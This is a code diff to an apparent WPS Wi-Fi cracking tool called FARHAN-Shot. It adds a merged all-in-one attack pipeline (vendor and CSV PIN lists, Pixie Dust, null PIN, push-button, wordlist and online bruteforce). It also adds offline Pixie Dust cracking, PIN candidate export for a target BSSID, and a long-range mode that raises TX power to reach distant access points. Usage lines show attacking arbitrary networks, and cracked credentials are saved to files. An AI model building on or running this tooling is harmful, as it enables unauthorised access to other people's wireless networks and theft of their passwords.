+    --full                   : All-in-one pipeline (token -> CSV PINs -> SSID hints
+                               -> vendor PINs -> Pixie Dust -> null -> PBC
+                               -> wordlist -> bruteforce)
+    --no-bruteforce          : With --full, skip the final bruteforce stage
+
 Output files (written automatically on crack success):
     FARHAN-Shot.txt          : Primary credentials file in script directory (fallback: ~/FARHAN-Shot.txt)
     Wifi.txt                 : Legacy credentials file in script directory (fallback: ~/Wifi.txt)
@@ -8109,6 +8681,12 @@ Example:
     %(prog)s -i wlan0 --scan-only --wps1-only            # Show only WPS 1.0 targets
     %(prog)s -i wlan0 --show-rfkill                      # Check RF-Kill status
     %(prog)s -i wlan0 -K --handle-rfkill                 # Auto-unblock RF-Kill then attack
+    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF --full         # Merged all-in-one pipeline
+    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF --full --no-bruteforce
+    %(prog)s -i wlan0 --scan-only --band 5G               # Scan only 5 GHz APs
+    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF --pin-csv my_pins.csv --all-pins
+    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF --long-range --pixie-retries 3 -P
+    %(prog)s --pixie-load dump.json                       # Offline Pixie crack
 """
 
 
@@ -8252,6 +8830,42 @@ if __name__ == '__main__':
     pull_group.add_argument('--token-import',        type=str, metavar='<file.json>',
                             help='Import credential tokens from a JSON file')
 
+    # -- CSV PIN handling / long-range / wider Wi-Fi support --------------------
+    csv_group = parser.add_argument_group(
+        'CSV PIN / long-range / Wi-Fi',
+        'Custom PIN CSV files, long-distance tuning and broader hardware support'
+    )
+    csv_group.add_argument('--pin-csv', action='append', type=str, default=None,
+                           metavar='<file.csv>',
+                           help='Load candidate PINs from a CSV/TXT file (repeatable). '
+                                'Accepts pin-only lists, pin,prefix rows or '
+                                'pin,bssid,ssid rows with headers.')
+    csv_group.add_argument('--pin-csv-export', type=str, default=None, metavar='<file.csv>',
+                           help='Export the generated PIN candidate list for --bssid to CSV and exit')
+    csv_group.add_argument('--long-range', '--far', dest='long_range', action='store_true',
+                           help='Long-distance profile: bigger timeouts, handshake retries, '
+                                'Pixie capture retries, longer scan waits, TX power boost')
+    csv_group.add_argument('--retries', type=int, default=None, metavar='<n>',
+                           help='Extra WPS handshake retries per PIN on timeout/stall [0]')
+    csv_group.add_argument('--pixie-retries', type=int, default=None, metavar='<n>',
+                           help='Full Pixie Dust capture retries when data is incomplete [1]')
+    csv_group.add_argument('--pixie-dump', type=str, default=None, metavar='<file.json>',
+                           help='Save the captured Pixie Dust dataset to JSON (re-crack offline)')
+    csv_group.add_argument('--pixie-load', type=str, default=None, metavar='<file.json>',
+                           help='Run pixiewps offline against a --pixie-dump dataset and exit')
+    csv_group.add_argument('--band', type=str, default=None, metavar='<2.4G|5G|6G|all>',
+                           help='Filter scan results to one band (default: all bands)')
+    csv_group.add_argument('--driver', type=str, default=None, metavar='<list>',
+                           help='wpa_supplicant driver list '
+                                '[default: nl80211,wext,hostapd,wired] with auto fallback')
+    csv_group.add_argument('--tx-power', type=float, default=None, metavar='<dBm>',
+                           help='Set interface TX power (dBm) for distant targets')
+    csv_group.add_argument('--full', action='store_true',
+                           help='Merged all-in-one pipeline: token -> CSV PINs -> SSID hints -> '
+                                'vendor/DB PINs -> Pixie Dust -> null PIN -> PBC -> wordlist -> bruteforce')
+    csv_group.add_argument('--no-bruteforce', action='store_true',
+                           help='With --full: skip the final online bruteforce stage')
+
     # -- FireSoft / OneShot credential-masking options --------------------------
     fs_group = parser.add_argument_group(
         'FireSoft / Phone (OneShot)',
@@ -8306,6 +8920,76 @@ if __name__ == '__main__':
         _USE_COLOR = False
         ok = '[+]'; err = '[-]'; ask = '[?]'
         info = '[i]'; warn = '[!]'; p_status = '[P]'
+
+    # -- Custom PIN CSV files (--pin-csv, repeatable) ---------------------------
+    for _csv_path in (getattr(args, 'pin_csv', None) or []):
+        if not os.path.exists(_csv_path):
+            print(f'{warn} PIN CSV not found: {_csv_path}')
+            continue
+        if _csv_path not in _EXTRA_PIN_CSV_PATHS:
+            _EXTRA_PIN_CSV_PATHS.append(_csv_path)
+    if _EXTRA_PIN_CSV_PATHS:
+        _csv_rows = sum(len(_load_pin_csv_entries(_p)) for _p in _EXTRA_PIN_CSV_PATHS)
+        print(f'{info} Loaded {_csv_rows} PIN row(s) from '
+              f'{len(_EXTRA_PIN_CSV_PATHS)} custom CSV file(s)')
+        if not any([getattr(args, 'pixie_dust', False),
+                    getattr(args, 'bruteforce', False),
+                    getattr(args, 'pbc', False),
+                    getattr(args, 'pin_pull', False),
+                    getattr(args, 'key_pull', False),
+                    getattr(args, 'auto', False),
+                    getattr(args, 'full', False),
+                    getattr(args, 'all_pins', False),
+                    getattr(args, 'wordlist', None),
+                    getattr(args, 'scan_only', False),
+                    getattr(args, 'pin_csv_export', None)]):
+            args.all_pins = True
+            print(f'{info} --pin-csv without a mode — running PIN-list attack (--all-pins)')
+
+    # -- Offline Pixie Dust crack (--pixie-load): no radio / interface needed ---
+    if getattr(args, 'pixie_load', None):
+        _off_pin = _pixie_offline_crack(
+            args.pixie_load,
+            forced_mode=getattr(args, 'pixie_mode', None),
+            full_range=getattr(args, 'pixie_force', False),
+            showcmd=getattr(args, 'show_pixie_cmd', False))
+        sys.exit(0 if _off_pin is not None else 1)
+
+    # -- Export candidate PIN CSV for a target (--pin-csv-export) --------------
+    if getattr(args, 'pin_csv_export', None):
+        if not args.bssid:
+            die('--pin-csv-export requires --bssid')
+        try:
+            _xvr = WPSVulnEngine().score(args.bssid, ssid=getattr(args, 'ssid', '') or '')
+            _xpins = [p for p in _xvr.suggested_pins if p]
+        except Exception:
+            _xpins = WPSpin().getList(args.bssid)
+        for _xp in _load_extra_csv_pins(args.bssid, getattr(args, 'ssid', '') or ''):
+            if _xp not in _xpins:
+                _xpins.append(_xp)
+        _xcnt = _export_pin_csv(args.pin_csv_export, args.bssid,
+                                getattr(args, 'ssid', '') or '', _xpins)
+        print(f'{ok} Exported {_xcnt} PIN candidate(s) to {args.pin_csv_export}')
+        sys.exit(0)
+
+    # -- Long-range profile (--long-range / --far) -------------------------------
+    if getattr(args, 'long_range', False):
+        args.timeout      = max(args.timeout, _LONG_RANGE['timeout'])
+        args.m57_timeout  = max(args.m57_timeout, _LONG_RANGE['m57_timeout'])
+        args.scan_retries = max(args.scan_retries, _LONG_RANGE['scan_retries'])
+        if getattr(args, 'retries', None) is None:
+            args.retries = _LONG_RANGE['retries']
+        if getattr(args, 'pixie_retries', None) is None:
+            args.pixie_retries = _LONG_RANGE['pixie_retries']
+        print(f'{info} Long-range profile active: timeout={args.timeout}s '
+              f'm57={args.m57_timeout}s retries={args.retries} '
+              f'pixie_retries={args.pixie_retries}')
+    else:
+        if getattr(args, 'retries', None) is None:
+            args.retries = 0
+        if getattr(args, 'pixie_retries', None) is None:
+            args.pixie_retries = 1
+    args.band = _normalize_band(getattr(args, 'band', None))
 
     # -- Credential token store (pin-pull / key-pull cache) ----------------------
     _token_store = None
@@ -8417,6 +9101,17 @@ if __name__ == '__main__':
     if not ifaceUp(args.interface):
         die('Unable to up interface "{}"'.format(args.interface))
 
+    # -- TX power boost: explicit --tx-power, or auto in --long-range mode ------
+    _tx_dbm = getattr(args, 'tx_power', None)
+    if _tx_dbm is None and getattr(args, 'long_range', False):
+        _tx_dbm = 20
+    if _tx_dbm is not None:
+        if _apply_tx_power(args.interface, _tx_dbm):
+            print(f'{info} TX power set to {_tx_dbm} dBm on {args.interface}')
+        else:
+            print(f'{warn} Could not set TX power on {args.interface} '
+                  f'(driver may not allow it — continuing)')
+
     # -- Non-associating wireless audit: inventory AP metadata without attack flows --
     if args.audit_scan:
         scanner = WiFiScanner(
@@ -8426,6 +9121,7 @@ if __name__ == '__main__':
             prefer_close=getattr(args, 'prefer_close', False),
             scan_retries=getattr(args, 'scan_retries', 3),
             no_retry=getattr(args, 'no_retry', False),
+            band_filter=getattr(args, 'band', None),
             include_all=True,
         )
         try:
@@ -8475,6 +9171,17 @@ if __name__ == '__main__':
         'save_ap':          getattr(args, 'save_ap', False),
         'token_store':      _token_store,
         'pixie_mode':       getattr(args, 'pixie_mode', None),
+        'long_range':       bool(getattr(args, 'long_range', False)),
+        'retries':          int(getattr(args, 'retries', 0) or 0),
+        'pixie_retries':    int(getattr(args, 'pixie_retries', 1) or 1),
+        'pixie_dump':       getattr(args, 'pixie_dump', None),
+        'driver':           getattr(args, 'driver', None),
+        'stall_limit':      (_LONG_RANGE['stall_limit']
+                             if getattr(args, 'long_range', False) else 15.0),
+        'scan_wait':        (_LONG_RANGE['scan_wait']
+                             if getattr(args, 'long_range', False) else 1.0),
+        'pixie_drain':      (_LONG_RANGE['pixie_drain']
+                             if getattr(args, 'long_range', False) else 1.50),
     }
 
     # -- --show-rfkill: display RF-Kill status and exit ---------------------------
@@ -8515,7 +9222,8 @@ if __name__ == '__main__':
                               prefer_close=getattr(args, 'prefer_close', False),
                               wps1_only=getattr(args, 'wps1_only', False),
                               scan_retries=getattr(args, 'scan_retries', 3),
-                              no_retry=getattr(args, 'no_retry', False))
+                              no_retry=getattr(args, 'no_retry', False),
+                              band_filter=getattr(args, 'band', None))
         os.system('clear')
         print(_load_banner())
         scanner.scan_only()
@@ -8550,7 +9258,8 @@ if __name__ == '__main__':
                                           prefer_close=getattr(args, 'prefer_close', False),
                                           wps1_only=getattr(args, 'wps1_only', False),
                                           scan_retries=getattr(args, 'scan_retries', 3),
-                                          no_retry=getattr(args, 'no_retry', False))
+                                          no_retry=getattr(args, 'no_retry', False),
+                                          band_filter=getattr(args, 'band', None))
                     if not args.loop:
                         print(f'{info} BSSID not specified (--bssid) — scanning for available networks')
                     network_info = scanner.prompt_network()
@@ -8636,6 +9345,11 @@ if __name__ == '__main__':
                     elif getattr(args, 'key_pull', False):
                         _key_pull_attack(companion, args.bssid,
                                          getattr(args, 'ssid', '') or '', args)
+
+                    # -- Full mode: merged all-in-one pipeline (--full) -----------
+                    elif getattr(args, 'full', False):
+                        _full_attack_pipeline(companion, args.bssid,
+                                              getattr(args, 'ssid', '') or '', args)
 
                     # -- Auto mode: confidence-ordered full attack pipeline --------
                     elif getattr(args, 'auto', False):
